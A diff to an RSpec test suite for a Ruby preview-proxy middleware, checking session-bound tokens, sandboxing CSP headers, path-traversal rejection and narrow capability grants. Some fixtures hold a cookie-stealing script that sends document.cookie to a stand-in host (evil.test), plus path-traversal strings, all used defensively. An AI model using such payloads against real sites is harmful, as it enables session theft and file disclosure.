@@ -8,6 +8,10 @@ RSpec.describe PreviewProxyMiddleware do
   let(:middleware) { described_class.new(inner_app) }
   let(:job) { Factories.job }
 
+  def session_host(panel, token)
+    "preview-panel-#{panel.id}-#{PreviewPanel::AccessToken.session_id_for(token)}.lvh.me"
+  end
+
   def env_for(host:, path: "/", method: "GET", body: nil, query: nil, cookie: nil)
     url = "http://#{host}#{path}"
     url += "?#{query}" if query
@@ -483,6 +487,14 @@ RSpec.describe PreviewProxyMiddleware do
       PreviewPanel.create!({ chat_session: chat_session, title: "Widget preview", visibility: "public" }.merge(attrs))
     end
 
+    # Version and mode are only selectable through a signed session token on
+    # its own disposable host, never through bare-host query parameters.
+    def session_env(panel, version: nil, mode: nil, path: "/")
+      token = PreviewPanel::AccessToken.issue(panel, version: version, mode: mode)
+      sid = PreviewPanel::AccessToken.session_id_for(token)
+      env_for(host: "preview-panel-#{panel.id}-#{sid}.lvh.me", path: path, query: "token=#{token}")
+    end
+
     it "streams the index.html attachment for the panel root path" do
       panel = create_panel
       panel.create_version!("index.html" => "<h1>hello</h1>")
@@ -510,7 +522,7 @@ RSpec.describe PreviewProxyMiddleware do
       first_version = panel.create_version!({ "notes.md" => "# V1" }, entry_file: "notes.md")
       panel.create_version!({ "report.pdf" => "%PDF-1.4" }, entry_file: "report.pdf")
 
-      status, headers, body = middleware.call(env_for(host: "preview-panel-#{panel.id}.lvh.me", query: "v=#{first_version.id}"))
+      status, headers, body = middleware.call(session_env(panel, version: first_version))
 
       expect(status).to eq(200)
       expect(headers["Content-Type"]).to eq("text/markdown")
@@ -533,19 +545,19 @@ RSpec.describe PreviewProxyMiddleware do
       first_version = panel.create_version!("index.html" => "<h1>v1</h1>")
       panel.create_version!("index.html" => "<h1>v2</h1>")
 
-      status, _, body = middleware.call(env_for(host: "preview-panel-#{panel.id}.lvh.me", query: "v=#{first_version.id}"))
+      status, _, body = middleware.call(session_env(panel, version: first_version))
 
       expect(status).to eq(200)
       expect(body.join).to eq("<h1>v1</h1>")
     end
 
-    it "returns 404 for an unknown version id" do
+    it "rejects a bare-host version choice outright" do
       panel = create_panel
       panel.create_version!("index.html" => "<h1>v1</h1>")
 
       status, _, _ = middleware.call(env_for(host: "preview-panel-#{panel.id}.lvh.me", query: "v=999999"))
 
-      expect(status).to eq(404)
+      expect(status).to eq(403)
     end
 
     it "returns 404 for a panel with no versions yet" do
@@ -576,13 +588,83 @@ RSpec.describe PreviewProxyMiddleware do
       expect(headers["Content-Type"]).to eq("text/javascript")
     end
 
-    it "applies the shared preview CSP" do
+    it "applies the interactive policy by default" do
       panel = create_panel
       panel.create_version!("index.html" => "<h1>hi</h1>")
 
       _, headers, _ = middleware.call(env_for(host: "preview-panel-#{panel.id}.lvh.me"))
 
-      expect(headers["Content-Security-Policy"]).to eq(described_class::PREVIEW_CSP)
+      policy = PreviewSession::Policy.for("interactive")
+      expect(headers["Content-Security-Policy"]).to eq(policy.content_security_policy)
+      expect(headers["Permissions-Policy"]).to eq(policy.permissions_policy)
+      expect(headers["Referrer-Policy"]).to eq("no-referrer")
+      expect(headers["X-Content-Type-Options"]).to eq("nosniff")
+    end
+
+    it "serves the static policy, which blocks scripts, when mode=static" do
+      panel = create_panel
+      panel.create_version!("index.html" => "<script>alert(1)</script>")
+
+      _, headers, _ = middleware.call(session_env(panel, mode: "static"))
+
+      expect(headers["Content-Security-Policy"]).to include("script-src 'none'")
+      expect(headers["Content-Security-Policy"]).not_to include("allow-scripts")
+    end
+
+    it "falls back to the default mode for an unknown mode param" do
+      panel = create_panel
+      panel.create_version!("index.html" => "<h1>hi</h1>")
+
+      _, headers, _ = middleware.call(session_env(panel, mode: "bogus"))
+
+      expect(headers["Content-Security-Policy"]).to eq(PreviewSession::Policy.for("interactive").content_security_policy)
+    end
+
+    it "rejects path traversal with 403, raw and percent-encoded" do
+      panel = create_panel
+      panel.create_version!("index.html" => "<h1>hi</h1>")
+
+      [ "/../secret", "/%2e%2e/secret", "/css/..%2f..%2fsecret" ].each do |path|
+        status, _, body = middleware.call(env_for(host: "preview-panel-#{panel.id}.lvh.me", path: path))
+        expect(status).to eq(403), "expected 403 for #{path}"
+        expect(body.join).not_to include("hi")
+      end
+    end
+
+    it "sets only a host-only, HttpOnly access cookie for a private panel and never a Syrus session cookie" do
+      panel = create_panel(visibility: "private")
+      panel.create_version!("index.html" => "<h1>hi</h1>")
+      token = PreviewPanel::AccessToken.issue(panel)
+
+      _, headers, _ = middleware.call(env_for(host: session_host(panel, token), query: "token=#{Rack::Utils.escape(token)}"))
+
+      cookies = Array(headers["set-cookie"]).join("\n")
+      expect(cookies).to include("#{described_class::PANEL_ACCESS_COOKIE}=")
+      expect(cookies.downcase).to include("httponly")
+      expect(cookies.downcase).not_to include("domain=")
+      expect(cookies).not_to include("_syrus_session")
+    end
+
+    it "does not serve one panel's files under another panel's origin" do
+      one = create_panel
+      one.create_version!("index.html" => "<h1>one</h1>", "secret.txt" => "one-secret")
+      two = create_panel
+      two.create_version!("index.html" => "<h1>two</h1>")
+
+      status, _, _ = middleware.call(env_for(host: "preview-panel-#{two.id}.lvh.me", path: "/secret.txt"))
+
+      expect(status).to eq(404)
+    end
+
+    it "serves hostile HTML as an inert, nosniff, sandboxed document" do
+      panel = create_panel
+      panel.create_version!("index.html" => "<script>fetch('https://evil.test/'+document.cookie)</script><form action='https://evil.test'></form>")
+
+      _, headers, _ = middleware.call(env_for(host: "preview-panel-#{panel.id}.lvh.me"))
+
+      csp = headers["Content-Security-Policy"]
+      expect(csp).to include("connect-src 'none'", "form-action 'none'", "frame-src 'none'", "sandbox allow-scripts")
+      expect(csp).not_to include("allow-same-origin", "allow-top-navigation", "allow-popups", "allow-forms", "allow-downloads")
     end
 
     it "returns 404 for an unknown panel id" do
@@ -667,6 +749,36 @@ RSpec.describe PreviewProxyMiddleware do
       expect(body.join).to eq("<h1>hi</h1>")
     end
 
+    it "binds a public panel's historical version and mode to its session token" do
+      panel = create_panel(visibility: "public")
+      old = panel.current_version
+      panel.create_version!("index.html" => "<script src='app.js'></script>", "app.js" => "old()")
+      panel.create_version!("index.html" => "new", "app.js" => "new()")
+      token = PreviewPanel::AccessToken.issue(panel, version: old, mode: "static")
+      sid = PreviewPanel::AccessToken.session_id_for(token)
+      host = "preview-panel-#{panel.id}-#{sid}.lvh.me"
+
+      status, = middleware.call(env_for(host: host, path: "/app.js", query: "token=#{token}"))
+      expect(status).to eq(404)
+
+      status, = middleware.call(env_for(host: host, path: "/index.html", query: "token=#{token}&mode=interactive"))
+      expect(status).to eq(403)
+      status, = middleware.call(env_for(host: host, path: "/index.html", query: "token=#{token}&v=#{panel.current_version.id}"))
+      expect(status).to eq(403)
+      status, headers, = middleware.call(env_for(host: host, path: "/index.html", query: "token=#{token}"))
+      expect(status).to eq(200)
+      expect(headers["Content-Security-Policy"]).not_to include("script-src 'self'")
+    end
+
+    it "refuses a public session host without a token and a public bare host choosing mode or version" do
+      panel = create_panel(visibility: "public")
+      sid = "0123456789abcdef"
+
+      expect(middleware.call(env_for(host: "preview-panel-#{panel.id}-#{sid}.lvh.me")).first).to eq(401)
+      expect(middleware.call(env_for(host: "preview-panel-#{panel.id}.lvh.me", query: "mode=interactive")).first).to eq(403)
+      expect(middleware.call(env_for(host: "preview-panel-#{panel.id}.lvh.me", query: "v=#{panel.current_version.id}")).first).to eq(403)
+    end
+
     it "rejects a private panel with no token" do
       panel = create_panel(visibility: "private")
 
@@ -714,16 +826,26 @@ RSpec.describe PreviewProxyMiddleware do
       expect(status).to eq(401)
     end
 
+    it "rejects a private panel request once the token's fixed expiry has passed" do
+      panel = create_panel(visibility: "private")
+      token = PreviewPanel::AccessToken.issue(panel)
+      allow(PreviewPanel::AccessToken).to receive(:expires_at_for).and_return(1.minute.ago)
+
+      status, = middleware.call(env_for(host: session_host(panel, token), query: "token=#{token}"))
+
+      expect(status).to eq(401)
+    end
+
     it "serves a private panel with a valid query token and sets a follow-up access cookie" do
       panel = create_panel(visibility: "private")
       token = PreviewPanel::AccessToken.issue(panel)
 
-      status, headers, body = middleware.call(env_for(host: "preview-panel-#{panel.id}.lvh.me", query: "token=#{token}"))
+      status, headers, body = middleware.call(env_for(host: session_host(panel, token), query: "token=#{token}"))
 
       expect(status).to eq(200)
       expect(body.join).to eq("<h1>hi</h1>")
       set_cookie = Array(headers["set-cookie"] || headers["Set-Cookie"]).join("; ")
-      expect(set_cookie).to include("_syrus_preview_panel_access=#{token}")
+      expect(set_cookie).to include("_syrus_preview_panel_access=#{Rack::Utils.escape(token)}")
       expect(set_cookie).to include("httponly")
       expect(set_cookie).to include("samesite=none")
     end
@@ -733,7 +855,7 @@ RSpec.describe PreviewProxyMiddleware do
       token = PreviewPanel::AccessToken.issue(panel)
 
       status, _, body = middleware.call(env_for(
-        host: "preview-panel-#{panel.id}.lvh.me",
+        host: session_host(panel, token),
         cookie: "_syrus_preview_panel_access=#{token}"
       ))
 
@@ -745,12 +867,197 @@ RSpec.describe PreviewProxyMiddleware do
       panel = create_panel(visibility: "private")
       token = PreviewPanel::AccessToken.issue(panel)
 
-      env = env_for(host: "preview-panel-#{panel.id}.lvh.me", query: "token=#{token}")
+      env = env_for(host: session_host(panel, token), query: "token=#{token}")
       env["HTTPS"] = "on"
       _, headers, _ = middleware.call(env)
 
       set_cookie = Array(headers["set-cookie"] || headers["Set-Cookie"]).join("; ")
       expect(set_cookie).to include("secure")
+    end
+    it "rejects a valid token presented on the legacy stable host" do
+      panel = create_panel(visibility: "private")
+      token = PreviewPanel::AccessToken.issue(panel)
+
+      status, = middleware.call(env_for(host: "preview-panel-#{panel.id}.lvh.me", query: "token=#{token}"))
+
+      expect(status).to eq(401)
+    end
+
+    it "rejects a token on another session's origin of the same panel" do
+      panel = create_panel(visibility: "private")
+      token = PreviewPanel::AccessToken.issue(panel)
+      other = PreviewPanel::AccessToken.issue(panel)
+
+      status, = middleware.call(env_for(host: session_host(panel, other), query: "token=#{token}"))
+
+      expect(status).to eq(401)
+    end
+
+    it "serves relative assets from the version the token is bound to, without a v param" do
+      panel = create_panel(visibility: "private")
+      old = panel.create_version!("index.html" => "<script src=app.js></script>", "app.js" => "old()")
+      panel.create_version!("index.html" => "<h1>new</h1>", "app.js" => "new()")
+      token = PreviewPanel::AccessToken.issue(panel, version: old)
+      host = session_host(panel, token)
+
+      _, _, doc = middleware.call(env_for(host: host, query: "token=#{token}&v=#{old.id}"))
+      status, _, asset = middleware.call(env_for(host: host, path: "/app.js", cookie: "_syrus_preview_panel_access=#{token}"))
+
+      expect(doc.join).to include("app.js")
+      expect(status).to eq(200)
+      expect(asset.join).to eq("old()")
+    end
+
+    it "rejects a v param that conflicts with the version the token is bound to" do
+      panel = create_panel(visibility: "private")
+      old = panel.create_version!("index.html" => "<h1>v1</h1>")
+      newer = panel.create_version!("index.html" => "<h1>v2</h1>")
+      token = PreviewPanel::AccessToken.issue(panel, version: old)
+
+      status, = middleware.call(env_for(host: session_host(panel, token), query: "token=#{token}&v=#{newer.id}"))
+
+      expect(status).to eq(403)
+    end
+
+    it "rejects a mode param that conflicts with the mode the token is bound to" do
+      panel = create_panel(visibility: "private")
+      panel.create_version!("index.html" => "<h1>hi</h1>")
+      token = PreviewPanel::AccessToken.issue(panel, mode: "static")
+
+      status, = middleware.call(env_for(host: session_host(panel, token), query: "token=#{token}&mode=interactive"))
+
+      expect(status).to eq(403)
+    end
+
+    it "serves a static-bound token with the static policy even without a mode param, including assets" do
+      panel = create_panel(visibility: "private")
+      panel.create_version!("index.html" => "<h1>hi</h1>", "app.js" => "x()")
+      token = PreviewPanel::AccessToken.issue(panel, mode: "static")
+      host = session_host(panel, token)
+
+      _, doc_headers, = middleware.call(env_for(host: host, query: "token=#{token}"))
+      _, asset_headers, = middleware.call(env_for(host: host, path: "/app.js", cookie: "_syrus_preview_panel_access=#{token}"))
+
+      [ doc_headers, asset_headers ].each do |headers|
+        expect(headers["Content-Security-Policy"]).to include("script-src 'none'")
+      end
+    end
+
+    it "binds interactive mode by default" do
+      panel = create_panel(visibility: "private")
+      expect(PreviewPanel::AccessToken.mode_for(PreviewPanel::AccessToken.issue(panel))).to eq("interactive")
+    end
+
+    it "gives every issued token its own disposable origin" do
+      panel = create_panel(visibility: "private")
+
+      sessions = Array.new(2) { PreviewPanel::AccessToken.session_id_for(PreviewPanel::AccessToken.issue(panel)) }
+
+      expect(sessions.uniq.size).to eq(2)
+      expect(sessions).to all(match(/\A[0-9a-f]{16}\z/))
+    end
+
+    it "does not forward a session-origin cookie to a different session origin" do
+      panel = create_panel(visibility: "private")
+      token = PreviewPanel::AccessToken.issue(panel)
+
+      status, = middleware.call(env_for(host: session_host(panel, PreviewPanel::AccessToken.issue(panel)),
+                                        cookie: "_syrus_preview_panel_access=#{token}"))
+
+      expect(status).to eq(401)
+    end
+  end
+
+  describe "capability broker bootstrap and grants" do
+    let(:user) { Factories.user }
+    let(:repository) { Factories.repository(user: user) }
+    let(:chat_session) { ChatSession.create!(user: user, repository: repository) }
+    let(:viewer_id) { SecureRandom.hex(8) }
+    let(:html) { "<!doctype html><html><head><title>t</title></head><body><script>boot()</script></body></html>" }
+    let(:panel) do
+      PreviewPanel.create!(chat_session: chat_session, title: "Widget", visibility: "private").tap do |created|
+        created.create_version!("index.html" => html, "app.js" => "x()")
+      end
+    end
+
+    before { allow(User).to receive(:chat_providers).and_return(%w[claude]) }
+
+    def serve(token, path: "/")
+      middleware.call(env_for(host: session_host(panel, token), path: path, query: "token=#{token}"))
+    end
+
+    it "injects the bootstrap ahead of preview code in interactive chrome-owned sessions" do
+      status, _, body = serve(PreviewPanel::AccessToken.issue(panel, mode: "interactive", viewer_id: viewer_id))
+      document = body.join
+
+      expect(status).to eq(200)
+      expect(document.index("data-syrus-preview-bootstrap")).to be < document.index("boot()")
+      expect(document).to include("<head><script data-syrus-preview-bootstrap>")
+    end
+
+    it "stays silent in static mode: no bootstrap, no scripts, no way to ask" do
+      _, headers, body = serve(PreviewPanel::AccessToken.issue(panel, mode: "static", viewer_id: viewer_id))
+
+      expect(body.join).to eq(html)
+      expect(headers["Content-Security-Policy"]).to include("script-src 'none'")
+    end
+
+    it "does not inject into pages opened without trusted chrome (no viewer in the token)" do
+      _, _, body = serve(PreviewPanel::AccessToken.issue(panel, mode: "interactive"))
+
+      expect(body.join).to eq(html)
+    end
+
+    it "does not touch non-HTML assets" do
+      _, _, body = serve(PreviewPanel::AccessToken.issue(panel, mode: "interactive", viewer_id: viewer_id), path: "/app.js")
+
+      expect(body.join).to eq("x()")
+    end
+
+    it "keeps every capability denied by default, with connections still closed below the shim" do
+      _, headers, = serve(PreviewPanel::AccessToken.issue(panel, mode: "interactive", viewer_id: viewer_id))
+
+      expect(headers["Content-Security-Policy"]).to include("connect-src 'none'", "form-action 'none'", "frame-src 'none'")
+      expect(headers["Content-Security-Policy"]).to include("sandbox allow-scripts")
+      expect(headers["Content-Security-Policy"]).not_to match(/allow-(top-navigation|popups|forms|downloads|same-origin|modals)/)
+      expect(headers["Permissions-Policy"]).to include("camera=()", "microphone=()", "geolocation=()", "clipboard-read=()", "clipboard-write=()")
+    end
+
+    it "widens the Permissions-Policy by exactly the granted device feature" do
+      token = PreviewPanel::AccessToken.issue(panel, mode: "interactive", viewer_id: viewer_id, devices: [ "camera" ])
+
+      _, headers, = serve(token)
+
+      expect(headers["Permissions-Policy"]).to include("camera=*", "microphone=()", "geolocation=()")
+    end
+
+    it "widens image, style, font and media sources by exactly the granted origin, and nothing else" do
+      token = PreviewPanel::AccessToken.issue(panel, mode: "interactive", viewer_id: viewer_id, asset_origins: [ "https://cdn.example.com" ])
+
+      _, headers, = serve(token)
+      csp = headers["Content-Security-Policy"]
+
+      expect(csp).to include("img-src 'self' data: blob: https://cdn.example.com", "style-src 'self' 'unsafe-inline' https://cdn.example.com")
+      expect(csp).to include("connect-src 'none'", "script-src 'self' 'unsafe-inline' 'unsafe-eval' blob:")
+    end
+
+    it "ignores device and asset claims on a static token" do
+      claims = { "panel_id" => panel.id, "exp" => 1.hour.from_now.to_i, "sid" => SecureRandom.hex(8), "ver" => panel.current_version.id, "mode" => "static", "vid" => viewer_id, "dev" => [ "camera" ], "ast" => [ "https://cdn.example.com" ] }
+      token = PreviewPanel::AccessToken.verifier.generate(claims, expires_in: 1.hour, purpose: PreviewPanel::AccessToken::PURPOSE)
+
+      _, headers, body = serve(token)
+
+      expect(headers["Permissions-Policy"]).to include("camera=()")
+      expect(headers["Content-Security-Policy"]).not_to include("cdn.example.com")
+      expect(body.join).to eq(html)
+    end
+
+    it "cannot be talked into a different mode or device set through the query string" do
+      token = PreviewPanel::AccessToken.issue(panel, mode: "interactive", viewer_id: viewer_id)
+
+      status, = middleware.call(env_for(host: session_host(panel, token), query: "token=#{token}&mode=static&devices=camera"))
+
+      expect(status).to eq(403)
     end
   end
 end
